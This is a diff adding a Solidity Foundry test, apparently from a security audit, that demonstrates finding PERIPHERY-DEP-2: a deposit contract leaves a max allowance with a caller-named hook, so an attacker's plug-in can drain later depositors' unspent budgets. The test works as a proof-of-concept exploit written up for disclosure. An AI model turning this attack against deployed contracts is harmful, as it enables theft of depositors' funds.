@@ -1,0 +1,54 @@
+// SPDX-License-Identifier: UNLICENSED
+pragma solidity 0.8.38;
+
+import {IHooks} from "@uniswap/v4-core/src/interfaces/IHooks.sol";
+import {PoolKey} from "@uniswap/v4-core/src/types/PoolKey.sol";
+import {PoolIdLibrary} from "@uniswap/v4-core/src/types/PoolId.sol";
+import {IAllowanceTransfer} from "permit2/src/interfaces/IAllowanceTransfer.sol";
+import {Access0x1Deposits} from "src/Access0x1Deposits.sol";
+import {Access0x1V4Hook} from "src/Access0x1V4Hook.sol";
+import {
+    StrangerPeripheryDepositsBase,
+    StrangerPeripheryHostileHook,
+    StrangerPeripheryThiefPlugin
+} from "./utils/StrangerPeriphery.sol";
+
+// FINDING PERIPHERY-DEP-2 (Medium, S1 S5 S7). Not compiled (.txt). To run: copy to test/, rename to .t.sol, forge test.
+// This test FAILS on the tree at 0623cf8: Alice pays 5e21 more than her shares cost (her whole unspent budget).
+contract StrangerPeripheryDepositsFindingTwo is StrangerPeripheryDepositsBase {
+    using PoolIdLibrary for PoolKey;
+
+    function setUp() public {
+        _depositsSetUp();
+    }
+
+    /// @notice F-DEP-2 (Medium, S1/S5/S7): `deposit` gives the hook the caller names an allowance of max uint256 on
+    ///         the pool's two tokens and never takes it back. A stranger who names his own contract as the hook gets
+    ///         that allowance on any token; a plug-in he sets on a pool then takes the unspent budget of whoever
+    ///         deposits into that pool through this contract.
+    function test_finding_residualAllowanceLetsAPlugInTakeTheUnspentBudget() public {
+        StrangerPeripheryThiefPlugin plugin = new StrangerPeripheryThiefPlugin();
+        PoolKey memory pool = PoolKey(currency0, currency1, 2500, TICK_SPACING, IHooks(address(hook)));
+        _open(pool, mallory, address(plugin));
+        plugin.init(address(deposits), mallory, address(_token(currency0)));
+        // 1. The stranger deposits through his own "hook" with one wei of budget: the contract approves it for max.
+        _token(currency0).mint(mallory, 10);
+        _token(currency1).mint(mallory, 10);
+        vm.startPrank(mallory);
+        _token(currency0).approve(address(deposits), 10);
+        _token(currency1).approve(address(deposits), 10);
+        deposits.deposit(Access0x1V4Hook(payable(address(plugin))), key, 0, 1, 1, mallory, _approval());
+        vm.stopPrank();
+        // 2. Alice deposits into the stranger's pool with a budget above the cost, as every caller is told to do.
+        vm.startPrank(alice);
+        _token(currency0).approve(address(deposits), type(uint256).max);
+        _token(currency1).approve(address(deposits), type(uint256).max);
+        hook.checkpoint(pool);
+        (uint256 c0,) = lens.cost(hook, pool.toId(), 1e21);
+        uint256 before = _token(currency0).balanceOf(alice);
+        deposits.deposit(hook, pool, 1e21, c0 + 5e21, c0 + 5e21, alice, _approval());
+        vm.stopPrank();
+        assertEq(before - _token(currency0).balanceOf(alice), c0, "Alice paid more than the shares cost");
+        assertEq(plugin.taken(), 0, "the plug-in took the unspent budget");
+    }
+}
